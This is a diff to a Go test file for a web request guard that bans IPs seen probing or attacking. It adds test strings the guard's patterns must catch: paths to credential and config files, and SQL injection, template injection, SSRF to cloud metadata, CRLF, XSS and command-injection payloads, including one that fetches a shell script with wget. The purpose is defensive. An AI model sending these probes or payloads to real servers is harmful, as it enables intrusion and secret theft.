@@ -25,6 +25,9 @@ func TestGuardProbeAndAttackPatterns(t *testing.T) {
 		"/.env", "/.git/config", "/wp-config.php.bak", "/backup.sql", "/site.zip",
 		"/phpmyadmin/index.php", "/xmlrpc.php", "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
 		"/actuator/env", "/cgi-bin/luci", "/phpinfo.php", "/.aws/credentials", "/shell.php",
+		"/.github/workflows/ci.yml", "/.netrc", "/id_rsa", "/docker-compose.yml", "/web.config",
+		"/appsettings.production.json", "/application-prod.yml", "/web-inf/web.xml", "/heapdump",
+		"/nacos/v1/auth/users", "/druid/index.html", "/xxl-job-admin/toLogin", "/debug/pprof/", "/wls-wsat/coordinatorporttype",
 	}
 	for _, p := range probes {
 		if !guardProbeRe.MatchString(p) {
@@ -38,6 +41,21 @@ func TestGuardProbeAndAttackPatterns(t *testing.T) {
 		"/index.php?s=/index/\\think\\app/invokefunction",
 		"/?q=<script>alert(1)</script>",
 		"/cgi?cmd=;wget http://x/a.sh",
+		"/app/..;/manager/html",
+		"/download?f=a.php%00.jpg",
+		"/?id=1%27%20or%20%271%27=%271",
+		"/?id=1 into outfile '/tmp/a'",
+		"/?u[$where]=1",
+		"/?name={{7*7}}",
+		"/?name=${7*7}",
+		"/?c=''.__class__.__mro__[1].__subclasses__()",
+		"/fetch?url=http://169.254.169.254/latest/meta-data/",
+		"/fetch?url=gopher://127.0.0.1:6379/_x",
+		"/?data=rO0ABXNy",
+		"/?r=a%0d%0aSet-Cookie:x=1",
+		"/ping?ip=1.1.1.1;cat%20/etc/issue",
+		"/ping?ip=1.1.1.1;cat${IFS}x",
+		"/?q=<img src=x onerror=1>",
 	}
 	for _, a := range attacks {
 		if !guardAttackRe.MatchString(guardDecode(a)) {
@@ -47,6 +65,9 @@ func TestGuardProbeAndAttackPatterns(t *testing.T) {
 	normal := []string{
 		"/", "/index.html", "/api/v1/users?page=2", "/static/app.3f2a.js", "/blog/how-to-select-from-a-list",
 		"/wp-content/uploads/2026/12/photo.jpg", "/environment", "/search?q=union+station", "/products/env-sensor",
+		"/missing", "/assets/app.js.map", "/favicon.ico", "/api/orders/404", "/compose", "/druid", "/nacos/v1/cs/configs?dataId=a",
+		"/api/users?filters[age][$gt]=18", "/list?a=1&&id=3", "/login?redirect=https://a.com/file", "/search?q=rock+and+roll+1=1st",
+		"/docs/application-guide", "/metrics", "/v2/_catalog", "/.well-known/acme-challenge/x", "/files/a..b.txt",
 	}
 	for _, n := range normal {
 		l := guardDecode(n)
@@ -128,18 +149,32 @@ func TestGuardWindowSlides(t *testing.T) {
 	cfg := defaultGuardConfig()
 	cfg.Enable = true
 	cfg.Window = 60
-	cfg.MaxNotFound = 5
+	cfg.MaxProbe = 5
 	g := newTestGuard(cfg)
 	base := time.Now().Add(-50 * time.Second)
-	// 4 misses, then a 5th 40s later: still inside the 60s window, so it bans.
+	// 4 probes, then a 5th 40s later: still inside the 60s window, so it bans.
 	for i := 0; i < 4; i++ {
-		g.observe("203.0.113.11", "a.com", "GET", "/missing", 404, base, testLoc)
+		g.observe("203.0.113.11", "a.com", "GET", "/.env", 404, base, testLoc)
 	}
 	if len(g.bans) != 0 {
 		t.Fatal("banned below threshold")
 	}
-	g.observe("203.0.113.11", "a.com", "GET", "/missing", 404, base.Add(40*time.Second), testLoc)
-	if b := g.bans["203.0.113.11"]; b == nil || b.Reason != guardReasonNotFound {
-		t.Fatalf("expected notfound ban, got %+v", b)
+	g.observe("203.0.113.11", "a.com", "GET", "/.env", 404, base.Add(40*time.Second), testLoc)
+	if b := g.bans["203.0.113.11"]; b == nil || b.Reason != guardReasonProbe {
+		t.Fatalf("expected probe ban, got %+v", b)
+	}
+}
+
+// Some services answer many 404s in normal use: they must never ban.
+func TestGuardIgnoresPlainNotFound(t *testing.T) {
+	cfg := defaultGuardConfig()
+	cfg.Enable = true
+	g := newTestGuard(cfg)
+	now := time.Now()
+	for i := 0; i < 1000; i++ {
+		g.observe("203.0.113.12", "a.com", "GET", "/api/items/missing", 404, now, testLoc)
+	}
+	if len(g.bans) != 0 {
+		t.Fatalf("plain 404s banned: %v", g.bans)
 	}
 }
